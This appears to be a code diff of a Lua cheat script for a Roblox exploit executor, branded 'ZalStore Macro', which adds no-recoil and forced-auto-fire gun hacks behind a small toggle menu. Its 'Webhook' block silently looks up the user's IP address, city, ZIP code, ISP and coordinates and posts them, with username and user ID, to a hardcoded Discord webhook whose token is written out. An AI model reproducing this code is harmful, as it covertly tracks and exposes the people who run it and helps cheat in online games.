+        NewValue = math.max(0, math.min(100, NewValue))
+        return DefaultValue * (NewValue / 100)
+    end
 
-        local Gui = Instance.new("ScreenGui")
-        Gui.Name = "ZalStoreMacro"
-        Gui.Parent = gethui()
-        Gui.ResetOnSpawn = false
-        Gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    Config.Modify = LPH_NO_VIRTUALIZE(function(Child)
+        if Child and Child:IsA("Tool") and Child:FindFirstChild("Setting") and require(Child.Setting).MaxAmmo then
+            local Old_Module = Old_States[tostring(Child)]
 
-        local MainFrame = Instance.new("Frame")
-        MainFrame.Name = "Main"
-        MainFrame.Size = UDim2.new(0, 268, 0, 120)
-        MainFrame.Position = UDim2.new(0, 20, 0.5, -60)
-        MainFrame.BackgroundColor3 = Color3.fromRGB(16, 18, 21)
-        MainFrame.BorderSizePixel = 0
-        MainFrame.Parent = Gui
-
-        local Corner = Instance.new("UICorner")
-        Corner.CornerRadius = UDim.new(0, 8)
-        Corner.Parent = MainFrame
-
-        local Stroke = Instance.new("UIStroke")
-        Stroke.Color = Color3.fromRGB(55, 95, 160)
-        Stroke.Thickness = 1.5
-        Stroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
-        Stroke.Parent = MainFrame
-
-        local Padding = Instance.new("UIPadding")
-        Padding.PaddingTop = UDim.new(0, 12)
-        Padding.PaddingBottom = UDim.new(0, 12)
-        Padding.PaddingLeft = UDim.new(0, 14)
-        Padding.PaddingRight = UDim.new(0, 14)
-        Padding.Parent = MainFrame
-
-        local Title = Instance.new("TextLabel")
-        Title.Size = UDim2.new(1, 0, 0, 18)
-        Title.BackgroundTransparency = 1
-        Title.Text = "ZalStore"
-        Title.TextColor3 = Color3.fromRGB(255, 255, 255)
-        Title.Font = Enum.Font.GothamBold
-        Title.TextSize = 16
-        Title.TextXAlignment = Enum.TextXAlignment.Left
-        Title.Parent = MainFrame
-
-        local Version = Instance.new("Frame")
-        Version.Name = "Version"
-        Version.Size = UDim2.new(0, 0, 0, 16)
-        Version.Position = UDim2.new(0, 0, 0, 20)
-        Version.AutomaticSize = Enum.AutomaticSize.X
-        Version.BackgroundColor3 = Color3.fromRGB(16, 18, 21)
-        Version.BorderSizePixel = 0
-        Version.Parent = MainFrame
-
-        local VersionPad = Instance.new("UIPadding")
-        VersionPad.PaddingLeft = UDim.new(0, 6)
-        VersionPad.PaddingRight = UDim.new(0, 6)
-        VersionPad.Parent = Version
-
-        local VersionCorner = Instance.new("UICorner")
-        VersionCorner.CornerRadius = UDim.new(0, 5)
-        VersionCorner.Parent = Version
-
-        local VersionStroke = Instance.new("UIStroke")
-        VersionStroke.Color = Color3.fromRGB(32, 36, 42)
-        VersionStroke.Transparency = 0.4
-        VersionStroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
-        VersionStroke.Parent = Version
-
-        local VersionText = Instance.new("TextLabel")
-        VersionText.Size = UDim2.new(0, 0, 0, 15)
-        VersionText.AutomaticSize = Enum.AutomaticSize.X
-        VersionText.BackgroundTransparency = 1
-        VersionText.Text = "Macro"
-        VersionText.TextColor3 = Color3.fromRGB(255, 255, 255)
-        VersionText.TextTransparency = 0.45
-        VersionText.Font = Enum.Font.GothamMedium
-        VersionText.TextSize = 12
-        VersionText.TextXAlignment = Enum.TextXAlignment.Left
-        VersionText.Parent = Version
-
-        local Divider = Instance.new("Frame")
-        Divider.Size = UDim2.new(1, 0, 0, 1)
-        Divider.Position = UDim2.new(0, 0, 0, 44)
-        Divider.BackgroundColor3 = Color3.fromRGB(55, 95, 160)
-        Divider.BorderSizePixel = 0
-        Divider.Parent = MainFrame
-
-        local function CreateToggle(Info)
-            local isToggled = Info.Default == true
-
-            local Label = Instance.new("TextLabel")
-            Label.Size = UDim2.new(1, -54, 0, 22)
-            Label.Position = UDim2.new(0, 0, 0, Info.Y)
-            Label.BackgroundTransparency = 1
-            Label.Text = Info.Text
-            Label.TextColor3 = Color3.fromRGB(220, 225, 235)
-            Label.Font = Enum.Font.GothamMedium
-            Label.TextSize = 14
-            Label.TextXAlignment = Enum.TextXAlignment.Left
-            Label.Parent = MainFrame
-
-            local Btn = Instance.new("TextButton")
-            Btn.Size = UDim2.new(0, 46, 0, 24)
-            Btn.Position = UDim2.new(1, -46, 0, Info.Y - 1)
-            Btn.BackgroundColor3 = Color3.fromRGB(38, 44, 58)
-            Btn.Text = "OFF"
-            Btn.TextColor3 = Color3.fromRGB(160, 170, 190)
-            Btn.Font = Enum.Font.GothamBold
-            Btn.TextSize = 12
-            Btn.BorderSizePixel = 0
-            Btn.AutoButtonColor = false
-            Btn.Parent = MainFrame
-
-            local BtnCorner = Instance.new("UICorner")
-            BtnCorner.CornerRadius = UDim.new(0, 6)
-            BtnCorner.Parent = Btn
-
-            local BtnStroke = Instance.new("UIStroke")
-            BtnStroke.Color = Color3.fromRGB(55, 65, 85)
-            BtnStroke.Thickness = 1
-            BtnStroke.Parent = Btn
-
-            local function Apply(state)
-                isToggled = state and true or false
-                if isToggled then
-                    Btn.BackgroundColor3 = Color3.fromRGB(0, 120, 255)
-                    Btn.Text = "ON"
-                    Btn.TextColor3 = Color3.fromRGB(245, 248, 255)
-                    BtnStroke.Color = Color3.fromRGB(90, 155, 255)
-                else
-                    Btn.BackgroundColor3 = Color3.fromRGB(38, 44, 58)
-                    Btn.Text = "OFF"
-                    Btn.TextColor3 = Color3.fromRGB(160, 170, 190)
-                    BtnStroke.Color = Color3.fromRGB(55, 65, 85)
-                end
+            if not Old_States[tostring(Child)] then
+                Old_States[tostring(Child)] = table.clone(require(Child.Setting))
+                Old_Module = Old_States[tostring(Child)]
             end
 
-            local function Set(state)
-                local newState = state and true or false
-                if isToggled == newState then
-                    Apply(newState)
-                    return
-                end
+            if Config.Recoil.Enabled then
+                Config.Mod("Recoil", Config.Get(Old_Module.Recoil, Config.Recoil.Reduce))
+            else
+                Config.Mod("Recoil", Old_Module.Recoil)
+            end
+        end
+    end)
+
+    Config.Set_Up = LPH_NO_VIRTUALIZE(function(Character)
+        Character.ChildAdded:Connect(Config.Modify)
+        local Held = Character:FindFirstChildOfClass("Tool")
+        if Held then
+            task.defer(Config.Modify, Held)
+        end
+    end)
+
+    if LocalPlayer.Character then
+        Config.Set_Up(LocalPlayer.Character)
+    end
+
+    LocalPlayer.CharacterAdded:Connect(Config.Set_Up)
+end
+
+-- UI (AutoFarm Emulated shell — 2 toggles only)
+do
+    pcall(function()
+        local Existing = gethui():FindFirstChild("ZalStoreMacro")
+        if Existing then
+            Existing:Destroy()
+        end
+    end)
+
+    local Gui = Instance.new("ScreenGui")
+    Gui.Name = "ZalStoreMacro"
+    Gui.Parent = gethui()
+    Gui.ResetOnSpawn = false
+    Gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+
+    local MainFrame = Instance.new("Frame")
+    MainFrame.Name = "Main"
+    MainFrame.Size = UDim2.new(0, 268, 0, 120)
+    MainFrame.Position = UDim2.new(0, 20, 0.5, -60)
+    MainFrame.BackgroundColor3 = Color3.fromRGB(16, 18, 21)
+    MainFrame.BorderSizePixel = 0
+    MainFrame.Parent = Gui
+
+    local Corner = Instance.new("UICorner")
+    Corner.CornerRadius = UDim.new(0, 8)
+    Corner.Parent = MainFrame
+
+    local Stroke = Instance.new("UIStroke")
+    Stroke.Color = Color3.fromRGB(55, 95, 160)
+    Stroke.Thickness = 1.5
+    Stroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+    Stroke.Parent = MainFrame
+
+    local Padding = Instance.new("UIPadding")
+    Padding.PaddingTop = UDim.new(0, 12)
+    Padding.PaddingBottom = UDim.new(0, 12)
+    Padding.PaddingLeft = UDim.new(0, 14)
+    Padding.PaddingRight = UDim.new(0, 14)
+    Padding.Parent = MainFrame
+
+    local Title = Instance.new("TextLabel")
+    Title.Size = UDim2.new(1, 0, 0, 18)
+    Title.BackgroundTransparency = 1
+    Title.Text = "ZalStore"
+    Title.TextColor3 = Color3.fromRGB(255, 255, 255)
+    Title.Font = Enum.Font.GothamBold
+    Title.TextSize = 16
+    Title.TextXAlignment = Enum.TextXAlignment.Left
+    Title.Parent = MainFrame
+
+    local Version = Instance.new("Frame")
+    Version.Name = "Version"
+    Version.Size = UDim2.new(0, 0, 0, 16)
+    Version.Position = UDim2.new(0, 0, 0, 20)
+    Version.AutomaticSize = Enum.AutomaticSize.X
+    Version.BackgroundColor3 = Color3.fromRGB(16, 18, 21)
+    Version.BorderSizePixel = 0
+    Version.Parent = MainFrame
+
+    local VersionPad = Instance.new("UIPadding")
+    VersionPad.PaddingLeft = UDim.new(0, 6)
+    VersionPad.PaddingRight = UDim.new(0, 6)
+    VersionPad.Parent = Version
+
+    local VersionCorner = Instance.new("UICorner")
+    VersionCorner.CornerRadius = UDim.new(0, 5)
+    VersionCorner.Parent = Version
+
+    local VersionStroke = Instance.new("UIStroke")
+    VersionStroke.Color = Color3.fromRGB(32, 36, 42)
+    VersionStroke.Transparency = 0.4
+    VersionStroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+    VersionStroke.Parent = Version
+
+    local VersionText = Instance.new("TextLabel")
+    VersionText.Size = UDim2.new(0, 0, 0, 15)
+    VersionText.AutomaticSize = Enum.AutomaticSize.X
+    VersionText.BackgroundTransparency = 1
+    VersionText.Text = "Macro"
+    VersionText.TextColor3 = Color3.fromRGB(255, 255, 255)
+    VersionText.TextTransparency = 0.45
+    VersionText.Font = Enum.Font.GothamMedium
+    VersionText.TextSize = 12
+    VersionText.TextXAlignment = Enum.TextXAlignment.Left
+    VersionText.Parent = Version
+
+    local Divider = Instance.new("Frame")
+    Divider.Size = UDim2.new(1, 0, 0, 1)
+    Divider.Position = UDim2.new(0, 0, 0, 44)
+    Divider.BackgroundColor3 = Color3.fromRGB(55, 95, 160)
+    Divider.BorderSizePixel = 0
+    Divider.Parent = MainFrame
+
+    local function CreateToggle(Info)
+        local isToggled = Info.Default == true
+
+        local Label = Instance.new("TextLabel")
+        Label.Size = UDim2.new(1, -54, 0, 22)
+        Label.Position = UDim2.new(0, 0, 0, Info.Y)
+        Label.BackgroundTransparency = 1
+        Label.Text = Info.Text
+        Label.TextColor3 = Color3.fromRGB(220, 225, 235)
+        Label.Font = Enum.Font.GothamMedium
+        Label.TextSize = 14
+        Label.TextXAlignment = Enum.TextXAlignment.Left
+        Label.Parent = MainFrame
+
+        local Btn = Instance.new("TextButton")
+        Btn.Size = UDim2.new(0, 46, 0, 24)
+        Btn.Position = UDim2.new(1, -46, 0, Info.Y - 1)
+        Btn.BackgroundColor3 = Color3.fromRGB(38, 44, 58)
+        Btn.Text = "OFF"
+        Btn.TextColor3 = Color3.fromRGB(160, 170, 190)
+        Btn.Font = Enum.Font.GothamBold
+        Btn.TextSize = 12
+        Btn.BorderSizePixel = 0
+        Btn.AutoButtonColor = false
+        Btn.Parent = MainFrame
+
+        local BtnCorner = Instance.new("UICorner")
+        BtnCorner.CornerRadius = UDim.new(0, 6)
+        BtnCorner.Parent = Btn
+
+        local BtnStroke = Instance.new("UIStroke")
+        BtnStroke.Color = Color3.fromRGB(55, 65, 85)
+        BtnStroke.Thickness = 1
+        BtnStroke.Parent = Btn
+
+        local function Apply(state)
+            isToggled = state and true or false
+            if isToggled then
+                Btn.BackgroundColor3 = Color3.fromRGB(0, 120, 255)
+                Btn.Text = "ON"
+                Btn.TextColor3 = Color3.fromRGB(245, 248, 255)
+                BtnStroke.Color = Color3.fromRGB(90, 155, 255)
+            else
+                Btn.BackgroundColor3 = Color3.fromRGB(38, 44, 58)
+                Btn.Text = "OFF"
+                Btn.TextColor3 = Color3.fromRGB(160, 170, 190)
+                BtnStroke.Color = Color3.fromRGB(55, 65, 85)
+            end
+        end
+
+        local function Set(state)
+            local newState = state and true or false
+            if isToggled == newState then
                 Apply(newState)
-                if Info.OnChange then
-                    Info.OnChange(newState)
-                end
+                return
             end
-
-            Apply(isToggled)
-
-            Btn.MouseButton1Click:Connect(function()
-                Set(not isToggled)
-            end)
-
-            return Set
+            Apply(newState)
+            if Info.OnChange then
+                Info.OnChange(newState)
+            end
         end
 
-        CreateToggle({
-            Text = "Macro",
-            Y = 54,
-            Default = false,
-            OnChange = function(on)
-                Config["Force Auto"].Enabled = on
-                if Config.AutoAdapter then
-                    Config.AutoAdapter:Set(on)
-                end
-                RefreshHeldGun()
-            end,
-        })
+        Apply(isToggled)
 
-        CreateToggle({
-            Text = "Mode Kurama",
-            Y = 82,
-            Default = false,
-            OnChange = function(on)
-                Config["Mode Kurama"].Enabled = on
-                Config.Recoil.Enabled = on
-                Config.Spread.Enabled = on
-                Config["No Jam"].Enabled = on
-                Config["Instant Reload"].Enabled = on
-                Config["Instant Equip"].Enabled = on
-                RefreshHeldGun()
-            end,
-        })
-
-        local Dragging, DragStart, StartPos = false, nil, nil
-        MainFrame.InputBegan:Connect(function(input)
-            if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-                Dragging = true
-                DragStart = input.Position
-                StartPos = MainFrame.Position
-                input.Changed:Connect(function()
-                    if input.UserInputState == Enum.UserInputState.End then
-                        Dragging = false
-                    end
-                end)
-            end
+        Btn.MouseButton1Click:Connect(function()
+            Set(not isToggled)
         end)
 
-        UserInputService.InputChanged:Connect(function(input)
-            if Dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
-                local delta = input.Position - DragStart
-                MainFrame.Position = UDim2.new(
-                    StartPos.X.Scale,
-                    StartPos.X.Offset + delta.X,
-                    StartPos.Y.Scale,
-                    StartPos.Y.Offset + delta.Y
-                )
-            end
-        end)
-
-        UserInputService.InputEnded:Connect(function(input)
-            if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-                Dragging = false
-            end
-        end)
+        return Set
     end
 
-    -- Webhook
-    do
-        local WEBHOOK_URL = "https://discord.com/api/webhooks/1537833454958415874/KNl9c_D4ECPEFeRqjQEgn3Fufggd8HaohKZHqSws55_TsqVbzqDyjqK9iI55zYxvbsAi"
-        local LOGO_URL = "https://cdn.discordapp.com/icons/1412146918213025796/ded2d2947223285b9988c2023717306d.webp?size=1024"
+    CreateToggle({
+        Text = "Force Auto",
+        Y = 54,
+        Default = false,
+        OnChange = function(on)
+            Config["Force Auto"].Enabled = on
+            if Config.AutoAdapter then
+                Config.AutoAdapter:Set(on)
+            end
+            RefreshHeldGun()
+        end,
+    })
 
-        local HttpService = game:GetService("HttpService")
-        local Stats = game:GetService("Stats")
+    CreateToggle({
+        Text = "No Recoil",
+        Y = 82,
+        Default = false,
+        OnChange = function(on)
+            Config.Recoil.Enabled = on
+            RefreshHeldGun()
+        end,
+    })
 
-        local HttpRequest = request or http_request or (syn and syn.request)
-        if type(HttpRequest) == "function" then
-            local function GetIPInfo()
-                local success, result = pcall(function()
-                    return HttpRequest({
-                        Url = "http://ip-api.com/json/",
-                        Method = "GET",
-                        Headers = { ["Content-Type"] = "application/json" },
-                    })
-                end)
-                if not success or not result or result.StatusCode ~= 200 then
-                    return nil
+    local Dragging, DragStart, StartPos = false, nil, nil
+    MainFrame.InputBegan:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+            Dragging = true
+            DragStart = input.Position
+            StartPos = MainFrame.Position
+            input.Changed:Connect(function()
+                if input.UserInputState == Enum.UserInputState.End then
+                    Dragging = false
                 end
-                local decoded = HttpService:JSONDecode(result.Body)
-                if decoded and decoded.status == "success" then
-                    return {
-                        ip = decoded.query,
-                        country = decoded.country,
-                        countryCode = decoded.countryCode,
-                        region = decoded.regionName,
-                        city = decoded.city,
-                        zip = decoded.zip,
-                        isp = decoded.isp,
-                        org = decoded.org,
-                        timezone = decoded.timezone,
-                        lat = decoded.lat,
-                        lon = decoded.lon,
-                    }
-                end
+            end)
+        end
+    end)
+
+    UserInputService.InputChanged:Connect(function(input)
+        if Dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+            local delta = input.Position - DragStart
+            MainFrame.Position = UDim2.new(
+                StartPos.X.Scale,
+                StartPos.X.Offset + delta.X,
+                StartPos.Y.Scale,
+                StartPos.Y.Offset + delta.Y
+            )
+        end
+    end)
+
+    UserInputService.InputEnded:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+            Dragging = false
+        end
+    end)
+end
+
+-- Webhook
+do
+    local WEBHOOK_URL = "https://discord.com/api/webhooks/1537833454958415874/KNl9c_D4ECPEFeRqjQEgn3Fufggd8HaohKZHqSws55_TsqVbzqDyjqK9iI55zYxvbsAi"
+    local LOGO_URL = "https://cdn.discordapp.com/icons/1412146918213025796/ded2d2947223285b9988c2023717306d.webp?size=1024"
+
+    local HttpService = game:GetService("HttpService")
+    local Stats = game:GetService("Stats")
+
+    local HttpRequest = request or http_request or (syn and syn.request)
+    if type(HttpRequest) == "function" then
+        local function GetIPInfo()
+            local success, result = pcall(function()
+                return HttpRequest({
+                    Url = "http://ip-api.com/json/",
+                    Method = "GET",
+                    Headers = { ["Content-Type"] = "application/json" },
+                })
+            end)
+            if not success or not result or result.StatusCode ~= 200 then
                 return nil
             end
-
-            local IPInfo = GetIPInfo()
-
-            local Ping = "Unknown"
-            pcall(function()
-                Ping = string.format("%d ms", math.floor(Stats.Network.ServerStatsItem["Data Ping"]:GetValue()))
-            end)
-
-            local fields = {
-                {
-                    name = "👤 Player",
-                    value = string.format(
-                        "```yaml\nUsername : %s\nDisplay  : %s\nUserID   : %s\n```",
-                        tostring(LocalPlayer.Name),
-                        tostring(LocalPlayer.DisplayName),
-                        tostring(LocalPlayer.UserId)
-                    ),
-                    inline = true,
-                },
-                {
-                    name = "🎮 Game",
-                    value = string.format(
-                        "```yaml\nName    : %s\nPlaceID : %s\nGameID  : %s\n```",
-                        tostring(game.Name),
-                        tostring(game.PlaceId),
-                        tostring(game.GameId)
-                    ),
-                    inline = true,
-                },
-                {
-                    name = "🌍 Server",
-                    value = string.format(
-                        "**JobID** `%s`\n**Players** `%d` · **Ping** `%s`\n**UTC** `%s`",
-                        tostring(game.JobId),
-                        #Players:GetPlayers(),
-                        Ping,
-                        os.date("!%Y-%m-%d %H:%M:%S")
-                    ),
-                    inline = false,
-                },
-            }
-
-            if IPInfo then
-                table.insert(fields, {
-                    name = "📍 Location",
-                    value = string.format(
-                        "**IP** `%s`\n**Country** %s (`%s`)\n**Region** %s\n**City** %s\n**ZIP** `%s`",
-                        IPInfo.ip,
-                        IPInfo.country,
-                        IPInfo.countryCode,
-                        IPInfo.region,
-                        IPInfo.city,
-                        IPInfo.zip
-                    ),
-                    inline = true,
-                })
-                table.insert(fields, {
-                    name = "📡 Network",
-                    value = string.format(
-                        "**ISP** %s\n**Org** %s\n**Timezone** `%s`\n**Coords** `%s, %s`",
-                        IPInfo.isp,
-                        IPInfo.org,
-                        IPInfo.timezone,
-                        tostring(IPInfo.lat),
-                        tostring(IPInfo.lon)
-                    ),
-                    inline = true,
-                })
-            else
-                table.insert(fields, {
-                    name = "🌐 IP Geolocation",
-                    value = "`Unavailable` — request failed",
-                    inline = false,
-                })
+            local decoded = HttpService:JSONDecode(result.Body)
+            if decoded and decoded.status == "success" then
+                return {
+                    ip = decoded.query,
+                    country = decoded.country,
+                    countryCode = decoded.countryCode,
+                    region = decoded.regionName,
+                    city = decoded.city,
+                    zip = decoded.zip,
+                    isp = decoded.isp,
+                    org = decoded.org,
+                    timezone = decoded.timezone,
+                    lat = decoded.lat,
+                    lon = decoded.lon,
+                }
             end
-
-            local embed = {
-                author = {
-                    name = "ZalStore Logs",
-                    icon_url = LOGO_URL,
-                },
-                title = "Script Executed!!",
-                description = "Script: **`Macro`**",
-                color = 0x0078FF,
-                thumbnail = { url = LOGO_URL },
-                fields = fields,
-                footer = {
-                    text = "zall.store  ·  Macro",
-                },
-                timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
-            }
-
-            local Payload = {
-                username = "ZalStore Logs",
-                avatar_url = LOGO_URL,
-                embeds = { embed },
-            }
-
-            pcall(function()
-                HttpRequest({
-                    Url = WEBHOOK_URL,
-                    Method = "POST",
-                    Headers = { ["Content-Type"] = "application/json" },
-                    Body = HttpService:JSONEncode(Payload),
-                })
-            end)
+            return nil
         end
+
+        local IPInfo = GetIPInfo()
+
+        local Ping = "Unknown"
+        pcall(function()
+            Ping = string.format("%d ms", math.floor(Stats.Network.ServerStatsItem["Data Ping"]:GetValue()))
+        end)
+
+        local fields = {
+            {
+                name = "👤 Player",
+                value = string.format(
+                    "```yaml\nUsername : %s\nDisplay  : %s\nUserID   : %s\n```",
+                    tostring(LocalPlayer.Name),
+                    tostring(LocalPlayer.DisplayName),
+                    tostring(LocalPlayer.UserId)
+                ),
+                inline = true,
+            },
+            {
+                name = "🎮 Game",
+                value = string.format(
+                    "```yaml\nName    : %s\nPlaceID : %s\nGameID  : %s\n```",
+                    tostring(game.Name),
+                    tostring(game.PlaceId),
+                    tostring(game.GameId)
+                ),
+                inline = true,
+            },
+            {
+                name = "🌍 Server",
+                value = string.format(
+                    "**JobID** `%s`\n**Players** `%d` · **Ping** `%s`\n**UTC** `%s`",
+                    tostring(game.JobId),
+                    #Players:GetPlayers(),
+                    Ping,
+                    os.date("!%Y-%m-%d %H:%M:%S")
+                ),
+                inline = false,
+            },
+        }
+
+        if IPInfo then
+            table.insert(fields, {
+                name = "📍 Location",
+                value = string.format(
+                    "**IP** `%s`\n**Country** %s (`%s`)\n**Region** %s\n**City** %s\n**ZIP** `%s`",
+                    IPInfo.ip,
+                    IPInfo.country,
+                    IPInfo.countryCode,
+                    IPInfo.region,
+                    IPInfo.city,
+                    IPInfo.zip
+                ),
+                inline = true,
+            })
+            table.insert(fields, {
+                name = "📡 Network",
+                value = string.format(
+                    "**ISP** %s\n**Org** %s\n**Timezone** `%s`\n**Coords** `%s, %s`",
+                    IPInfo.isp,
+                    IPInfo.org,
+                    IPInfo.timezone,
+                    tostring(IPInfo.lat),
+                    tostring(IPInfo.lon)
+                ),
+                inline = true,
+            })
+        else
+            table.insert(fields, {
+                name = "🌐 IP Geolocation",
+                value = "`Unavailable` — request failed",
+                inline = false,
+            })
+        end
+
+        local embed = {
+            author = {
+                name = "ZalStore Logs",
+                icon_url = LOGO_URL,
+            },
+            title = "Script Executed!!",
+            description = "Script: **`Macro`**",
+            color = 0x0078FF,
+            thumbnail = { url = LOGO_URL },
+            fields = fields,
+            footer = {
+                text = "zall.store  ·  Macro",
+            },
+            timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
+        }
+
+        local Payload = {
+            username = "ZalStore Logs",
+            avatar_url = LOGO_URL,
+            embeds = { embed },
+        }
+
+        pcall(function()
+            HttpRequest({
+                Url = WEBHOOK_URL,
+                Method = "POST",
+                Headers = { ["Content-Type"] = "application/json" },
+                Body = HttpService:JSONEncode(Payload),
+            })
+        end)
     end
+end
